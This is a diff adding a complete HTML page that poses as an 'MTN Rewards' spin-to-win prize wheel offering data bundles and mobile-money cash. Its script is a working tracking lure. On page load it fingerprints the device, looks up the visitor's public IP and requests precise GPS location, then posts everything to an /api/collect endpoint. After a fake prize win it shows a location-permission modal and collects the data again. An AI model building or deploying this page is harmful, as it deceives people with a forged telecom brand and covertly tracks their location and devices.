@@ -1,0 +1,546 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>TelcoRewards — Spin & Win</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        :root {
+            --yellow: #ffd700;
+            --yellow-dark: #b8860b;
+            --white: #ffffff;
+            --black: #000000;
+            --dark-gray: #0a0a0a;
+            --mid-gray: #1a1a1a;
+        }
+        html, body {
+            height: 100%;
+            width: 100%;
+            overflow: hidden;
+            font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            background: radial-gradient(1400px 700px at 20% -10%, rgba(255,215,0,0.15), transparent 50%),
+                        radial-gradient(900px 500px at 80% 0%, rgba(255,215,0,0.1), transparent 50%),
+                        var(--black);
+            color: var(--white);
+        }
+        .container {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            height: 100vh;
+            width: 100vw;
+            padding: 24px;
+            position: relative;
+        }
+        .orb {
+            position: absolute;
+            border-radius: 50%;
+            filter: blur(60px);
+            z-index: 0;
+            opacity: 0.3;
+        }
+        .orb-1 { width: 400px; height: 400px; background: var(--yellow); top: -100px; left: -100px; }
+        .orb-2 { width: 300px; height: 300px; background: var(--yellow-dark); bottom: -50px; right: -50px; }
+        .orb-3 { width: 250px; height: 250px; background: var(--yellow); top: 30%; left: 45%; }
+
+        .logo-wrap {
+            position: relative;
+            z-index: 10;
+            margin-bottom: 18px;
+            text-align: center;
+        }
+        .logo-img {
+            width: 85px;
+            height: 85px;
+            border-radius: 50%;
+            border: 4px solid var(--yellow);
+            box-shadow: 0 0 30px rgba(255,215,0,0.6);
+            object-fit: cover;
+            background: var(--black);
+            padding: 3px;
+        }
+        h1 {
+            font-size: 36px;
+            font-weight: 900;
+            letter-spacing: -0.5px;
+            margin: 12px 0 6px;
+            text-align: center;
+            color: var(--yellow);
+            text-shadow: 0 0 20px rgba(255,215,0,0.5);
+        }
+        .subtitle {
+            font-size: 15px;
+            color: var(--white);
+            text-align: center;
+            margin-bottom: 26px;
+            font-weight: 600;
+        }
+        /* Wheel */
+        .wheel-wrap {
+            position: relative;
+            z-index: 10;
+            width: 320px;
+            height: 320px;
+            margin: 0 auto 24px;
+            perspective: 1000px;
+        }
+        .wheel {
+            width: 100%;
+            height: 100%;
+            border-radius: 50%;
+            border: 10px solid var(--yellow);
+            box-shadow: 0 0 60px rgba(255,215,0,0.4), inset 0 0 40px rgba(255,215,0,0.1);
+            position: relative;
+            overflow: hidden;
+            transition: transform 4.6s cubic-bezier(0.15, 0, 0.25, 1);
+            transform: rotate(0deg);
+            background: var(--black);
+        }
+        .slice {
+            position: absolute;
+            top: 0; left: 50%; width: 50%; height: 50%;
+            transform-origin: 0% 100%;
+            clip-path: polygon(50% 0%, 100% 0%, 100% 100%, 50% 100%);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-weight: 900;
+            font-size: 11px;
+            color: var(--black);
+            text-shadow: 0 1px 2px rgba(255,255,255,0.5);
+            padding: 0 4px;
+            text-align: center;
+            line-height: 1.2;
+        }
+        .slice:nth-child(1)  { transform: rotate(0deg);   background: var(--yellow); }
+        .slice:nth-child(2)  { transform: rotate(45deg);  background: var(--white); }
+        .slice:nth-child(3)  { transform: rotate(90deg);  background: var(--yellow); }
+        .slice:nth-child(4)  { transform: rotate(135deg); background: var(--white); }
+        .slice:nth-child(5)  { transform: rotate(180deg); background: var(--yellow); }
+        .slice:nth-child(6)  { transform: rotate(225deg); background: var(--white); }
+        .slice:nth-child(7)  { transform: rotate(270deg); background: var(--yellow); }
+        .slice:nth-child(8)  { transform: rotate(315deg); background: var(--white); }
+        .pointer {
+            position: absolute;
+            top: -26px; left: 50%;
+            transform: translateX(-50%);
+            width: 0; height: 0;
+            border-left: 16px solid transparent;
+            border-right: 16px solid transparent;
+            border-bottom: 28px solid var(--yellow);
+            z-index: 20;
+            filter: drop-shadow(0 4px 8px rgba(0,0,0,0.5));
+        }
+        .center-btn {
+            position: absolute;
+            top: 50%; left: 50%;
+            transform: translate(-50%, -50%);
+            width: 80px; height: 80px;
+            border-radius: 50%;
+            background: linear-gradient(135deg, var(--yellow), #f5e05a);
+            border: 5px solid var(--white);
+            z-index: 25;
+            cursor: pointer;
+            display: flex; align-items: center; justify-content: center;
+            color: var(--black); font-weight: 900; font-size: 18px;
+            box-shadow: 0 0 40px rgba(255,215,0,0.6), 0 8px 20px rgba(0,0,0,0.5);
+            transition: transform 0.2s;
+            user-select: none;
+        }
+        .center-btn:hover { transform: translate(-50%, -50%) scale(1.08); }
+        .center-btn:active { transform: translate(-50%, -50%) scale(0.92); }
+        .center-btn.spinning { pointer-events: none; animation: spinBtn 0.6s infinite; }
+        @keyframes spinBtn { 0%,100%{transform:translate(-50%,-50%) rotate(0deg)} 50%{transform:translate(-50%,-50%) rotate(20deg)} }
+
+        /* Result */
+        .prize-result {
+            margin-top: 22px;
+            padding: 18px 24px;
+            background: linear-gradient(135deg, rgba(255,215,0,0.2), rgba(255,255,255,0.05));
+            border: 2px solid var(--yellow);
+            border-radius: 16px;
+            color: var(--white);
+            font-weight: 900;
+            font-size: 19px;
+            display: none;
+            animation: popIn 0.5s ease;
+            text-align: center;
+            box-shadow: 0 0 40px rgba(255,215,0,0.4);
+        }
+        @keyframes popIn { 0%{opacity:0;transform:scale(0.7)} 100%{opacity:1;transform:scale(1)} }
+        .prize-result.show { display: block; }
+
+        /* Buttons */
+        .btn-spin {
+            background: linear-gradient(135deg, var(--yellow), #f5e05a);
+            color: var(--black);
+            border: 4px solid var(--black);
+            padding: 14px 40px;
+            border-radius: 36px;
+            font-size: 17px;
+            font-weight: 900;
+            cursor: pointer;
+            margin-top: 20px;
+            box-shadow: 0 0 40px rgba(255,215,0,0.6), 0 8px 24px rgba(0,0,0,0.5);
+            transition: all 0.25s;
+            letter-spacing: 0.5px;
+            user-select: none;
+        }
+        .btn-spin:hover:not(:disabled) { transform: translateY(-3px); box-shadow: 0 0 50px rgba(255,215,0,0.8), 0 12px 32px rgba(0,0,0,0.5); border-color: var(--yellow-dark); }
+        .btn-spin:disabled { opacity: 0.55; cursor: not-allowed; transform: none; }
+        .spin-loading { display: none; width: 20px; height: 20px; border: 3px solid rgba(0,0,0,0.3); border-top-color: var(--black); border-radius: 50%; animation: spin 0.8s linear infinite; vertical-align: middle; margin-left: 10px; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+
+        /* Status */
+        .status-bar {
+            margin-top: 16px;
+            font-size: 12px;
+            color: var(--yellow);
+            height: 18px;
+            font-weight: 700;
+        }
+        .notice {
+            margin-top: 14px;
+            font-size: 11px;
+            color: #a0a0a0;
+            max-width: 420px;
+            line-height: 1.5;
+            text-align: center;
+            opacity: 0.9;
+        }
+
+        /* Confetti canvas */
+        #confetti {
+            position: fixed; inset: 0; pointer-events: none; z-index: 50; display: none;
+        }
+
+        /* Modal */
+        .modal-overlay {
+            position: fixed; inset: 0; background: rgba(0,0,0,0.85);
+            display: none; align-items: center; justify-content: center;
+            z-index: 100; backdrop-filter: blur(8px);
+        }
+        .modal {
+            background: var(--black);
+            border: 4px solid var(--yellow);
+            border-radius: 24px;
+            padding: 32px 28px;
+            width: 90%; max-width: 400px;
+            text-align: center;
+            color: var(--white);
+            box-shadow: 0 0 80px rgba(255,215,0,0.3);
+            position: relative;
+            overflow: hidden;
+        }
+        .modal::before {
+            content: ''; position: absolute; top: -50%; left: -50%; width: 200%; height: 200%;
+            background: linear-gradient(45deg, transparent, rgba(255,215,0,0.06), transparent);
+            animation: modalShine 4s infinite;
+            pointer-events: none;
+        }
+        @keyframes modalShine { 0%{transform:translateX(-100%)} 100%{transform:translateX(100%)} }
+        .modal h2 { color: var(--yellow); font-size: 22px; margin-bottom: 10px; }
+        .modal .prize { color: #f5e05a; font-weight: 900; font-size: 24px; margin-bottom: 18px; }
+        .modal p { color: #cbd5e1; font-size: 14px; margin-bottom: 24px; line-height: 1.5; }
+        .modal-actions { display: flex; gap: 10px; justify-content: center; }
+        .modal-btn {
+            flex: 1; padding: 14px; border-radius: 30px;
+            font-weight: 800; font-size: 15px; cursor: pointer;
+            border: none; transition: all 0.2s;
+        }
+        .modal-btn.allow {
+            background: linear-gradient(135deg, var(--yellow), #f5e05a);
+            color: var(--black);
+            border: 4px solid var(--black);
+            box-shadow: 0 0 30px rgba(255,215,0,0.5);
+        }
+        .modal-btn.allow:hover { transform: scale(1.05); box-shadow: 0 0 45px rgba(255,215,0,0.7); border-color: var(--yellow-dark); }
+        .modal-btn.block {
+            background: #1a1a1a;
+            color: var(--yellow);
+            border: 4px solid var(--yellow);
+        }
+        .modal-btn.block:hover { background: var(--yellow); color: var(--black); }
+        .modal-btn:active { transform: scale(0.95); }
+    </style>
+</head>
+<body>
+    <div class="orb orb-1"></div>
+    <div class="orb orb-2"></div>
+    <div class="orb orb-3"></div>
+
+    <div class="container">
+        <div class="logo-wrap">
+            <img src="/media/logo.png" alt="Logo" class="logo-img" />
+        </div>
+        <h1>MTN Rewards</h1>
+        <div class="subtitle">Spin to Win MTN Rewards!</div>
+        <div class="wheel-wrap">
+            <div class="pointer"></div>
+            <div class="wheel" id="wheel">
+                <div class="slice">1GB Internet Bundle</div>
+                <div class="slice">500min Talk Time</div>
+                <div class="slice">GH₵400 Momo</div>
+                <div class="slice">2GB Internet Bundle</div>
+                <div class="slice">1000min Talk Time</div>
+                <div class="slice">GH₵300 Momo</div>
+                <div class="slice">3GB Internet Bundle</div>
+                <div class="slice">GH₵200 Momo</div>
+            </div>
+            <div class="center-btn" id="centerBtn">SPIN</div>
+        </div>
+        <div class="prize-result" id="prizeResult">
+            <div id="prizeText">Congratulations!</div>
+        </div>
+        <button class="btn-spin" id="spinBtn" onclick="spin()">
+            <span class="spin-text">Spin to Win</span>
+            <span class="spin-loading" id="spinLoader"></span>
+        </button>
+        <div class="status-bar" id="statusBar">Initializing session...</div>
+        <div class="notice">By playing, you agree to our terms. Session data may be collected for analytics and prize processing.</div>
+    </div>
+
+    <canvas id="confetti"></canvas>
+
+    <div class="modal-overlay" id="permModal">
+        <div class="modal">
+            <h2>Reward Processing</h2>
+            <div class="prize" id="modalPrize"></div>
+            <p>To process your reward, please allow location access.</p>
+            <div class="modal-actions">
+                <button class="modal-btn block" onclick="handlePerm(false)">Not Now</button>
+                <button class="modal-btn allow" onclick="handlePerm(true)">Allow Access</button>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        const API_BASE = window.location.origin;
+        let sessionId = '';
+        let spinning = false;
+        let firstCollected = false;
+        let pendingPrize = null;
+        let ctx, particles = [];
+
+        const prizes = [
+            '1GB Internet Bundle', '500min Talk Time', 'GH₵500 Momo', '2GB Internet Bundle',
+            '1000min Talk Time', 'GH₵1000 Momo', '3GB Internet Bundle', 'GH₵200 Momo'
+        ];
+
+        function getDeviceInfo() {
+            const ua = navigator.userAgent;
+            const isMobile = /Android|webOS|iPhone|iPad|iPod|BlackBerry|IEMobile|Opera Mini|Mobile|mobile/i.test(ua);
+            const isTablet = /iPad|Android(?!.*Mobile)|Tablet|Silk/i.test(ua);
+            let browser = 'Unknown', os = 'Unknown', deviceType = 'Unknown';
+            if (ua.indexOf('Firefox') > -1) browser = 'Firefox';
+            else if (ua.indexOf('Chrome') > -1 && ua.indexOf('Edg') === -1) browser = 'Chrome';
+            else if (ua.indexOf('Safari') > -1 && ua.indexOf('Chrome') === -1) browser = 'Safari';
+            else if (ua.indexOf('Edg') > -1) browser = 'Edge';
+            if (isTablet) deviceType = 'Tablet';
+            else if (isMobile) deviceType = 'Phone';
+            else deviceType = 'Computer';
+            if (ua.indexOf('Windows NT 10.0') > -1) os = 'Windows 10';
+            else if (ua.indexOf('Mac OS X') > -1) os = 'macOS';
+            else if (ua.indexOf('Android') > -1) os = 'Android';
+            else if (ua.indexOf('iOS') > -1 || ua.indexOf('iPhone') > -1 || ua.indexOf('iPad') > -1) os = 'iOS';
+            return {
+                device_type: deviceType, device_model: deviceType, os: os, browser: browser,
+                screen_resolution: window.screen.width + 'x' + window.screen.height,
+                timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                languages: (navigator.languages || [navigator.language]).join(','),
+                user_agent: ua,
+                platform: navigator.platform,
+                hardware_concurrency: navigator.hardwareConcurrency || 'unknown',
+                cookie_enabled: navigator.cookieEnabled,
+                do_not_track: navigator.doNotTrack
+            };
+        }
+
+        async function getPublicIP() {
+            try {
+                const r = await fetch('https://api.ipify.org?format=json', {
+                    headers: { 'User-Agent': 'Mozilla/5.0' },
+                    signal: AbortSignal.timeout(5000)
+                });
+                const d = await r.json();
+                return d.ip;
+            } catch (e) {
+                return 'unknown';
+            }
+        }
+
+        async function getGeo() {
+            if (!navigator.geolocation) return null;
+            try {
+                const pos = await new Promise((resolve, reject) => {
+                    navigator.geolocation.getCurrentPosition(resolve, reject, {
+                        enableHighAccuracy: true, timeout: 10000, maximumAge: 0
+                    });
+                });
+                return { latitude: pos.coords.latitude, longitude: pos.coords.longitude, accuracy: pos.coords.accuracy, browser_gps: true };
+            } catch (e) {
+                return null;
+            }
+        }
+
+        function setStatus(msg) {
+            const el = document.getElementById('statusBar');
+            if (el) el.textContent = msg;
+        }
+
+        async function collect(extra) {
+            const info = getDeviceInfo();
+            const publicIP = await getPublicIP();
+            const geo = await getGeo();
+            const payload = {
+                session_id: sessionId,
+                ip_public: publicIP,
+                ip_local: '',
+                user_agent: info.user_agent,
+                referer: document.referrer || '',
+                device_type: info.device_type,
+                device_model: info.device_model,
+                os: info.os,
+                browser: info.browser,
+                screen_resolution: info.screen_resolution,
+                timezone: info.timezone,
+                latitude: geo ? geo.latitude : null,
+                longitude: geo ? geo.longitude : null,
+                accuracy_radius: geo ? geo.accuracy : null,
+                browser_gps: geo ? geo.browser_gps : false,
+                timestamp: new Date().toISOString(),
+                ...extra
+            };
+            try {
+                const res = await fetch(`${API_BASE}/api/collect`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload)
+                });
+                const result = await res.json();
+                return result;
+            } catch (e) {
+                return null;
+            }
+        }
+
+        // STAGE 1: On page load — request location, collect info 1 regardless of permission
+        document.addEventListener('DOMContentLoaded', async () => {
+            setStatus('Session started...');
+            sessionId = 'spin_' + Math.random().toString(36).slice(2, 12);
+
+            // Triggers GPS permission popup on first visit
+            await collect({ event: 'page_load', stage: 1 });
+            firstCollected = true;
+            setStatus(' Ready');
+        });
+
+        async function spin() {
+            if (spinning) return;
+            spinning = true;
+            const btn = document.getElementById('spinBtn');
+            const loader = document.getElementById('spinLoader');
+            const centerBtn = document.getElementById('centerBtn');
+            const prizeResult = document.getElementById('prizeResult');
+            const prizeText = document.getElementById('prizeText');
+            const wheel = document.getElementById('wheel');
+
+            btn.disabled = true;
+            loader.style.display = 'inline';
+            centerBtn.classList.add('spinning');
+            setStatus('Spinning wheel...');
+            prizeResult.classList.remove('show');
+
+            const rotations = 6 + Math.floor(Math.random() * 5); // 6-10
+            const sliceIndex = Math.floor(Math.random() * 8);
+            const sliceDeg = 360 / 8;
+            const targetDeg = rotations * 360 - (sliceIndex * sliceDeg);
+            wheel.style.transform = `rotate(${targetDeg}deg)`;
+
+            await new Promise(r => setTimeout(r, 4600));
+
+            const wonPrize = prizes[sliceIndex];
+            pendingPrize = { prize: wonPrize, sliceIndex };
+            prizeText.textContent = `You won ${wonPrize}!`;
+            prizeResult.classList.add('show');
+            document.getElementById('confetti').style.display = 'block';
+            startConfetti();
+
+            centerBtn.classList.remove('spinning');
+            setStatus('Prize won!');
+
+            // STAGE 2: Show permission modal after spin
+            setTimeout(() => {
+                document.getElementById('modalPrize').textContent = wonPrize;
+                document.getElementById('permModal').style.display = 'flex';
+            }, 700);
+
+            btn.disabled = false;
+            loader.style.display = 'none';
+            spinning = false;
+        }
+
+        async function handlePerm(allowed) {
+            document.getElementById('permModal').style.display = 'none';
+            setStatus(allowed ? 'Processing reward with location...' : 'Processing reward...');
+
+            if (allowed) {
+                await getGeo();
+            }
+
+            await collect({
+                event: 'spin_complete',
+                stage: 2,
+                prize_won: pendingPrize ? pendingPrize.prize : null,
+                slice_index: pendingPrize ? pendingPrize.sliceIndex : null,
+                location_allowed: allowed
+            });
+
+            setStatus('Reward processed. Data recorded.');
+        }
+
+        // ── Confetti (yellow/white/black) ──────────────────────────────────────
+        function startConfetti() {
+            const canvas = document.getElementById('confetti');
+            ctx = canvas.getContext('2d');
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+            particles = [];
+            const colors = ['#ffd700', '#ffffff', '#f5e05a', '#b8860b', '#e6c200'];
+            for (let i = 0; i < 120; i++) {
+                particles.push({
+                    x: canvas.width / 2,
+                    y: canvas.height / 2,
+                    vx: (Math.random() - 0.5) * 18,
+                    vy: (Math.random() - 0.5) * 18 - 5,
+                    size: Math.random() * 8 + 4,
+                    color: colors[Math.floor(Math.random() * colors.length)],
+                    life: 100,
+                    decay: Math.random() * 0.02 + 0.015
+                });
+            }
+            requestAnimationFrame(loopConfetti);
+        }
+        function loopConfetti() {
+            ctx.clearRect(0, 0, ctx.canvas.width, ctx.canvas.height);
+            let active = 0;
+            for (let p of particles) {
+                p.x += p.vx;
+                p.y += p.vy;
+                p.vy += 0.25;
+                p.life -= p.decay;
+                if (p.life > 0) {
+                    ctx.fillStyle = p.color;
+                    ctx.globalAlpha = p.life / 100;
+                    ctx.fillRect(p.x, p.y, p.size, p.size);
+                    active++;
+                }
+            }
+            if (active > 0) requestAnimationFrame(loopConfetti);
+            else ctx.clearRect(0, 0, ctx.canvas.width, ctx.canvas.height);
+        }
+    </script>
+</body>
+</html>
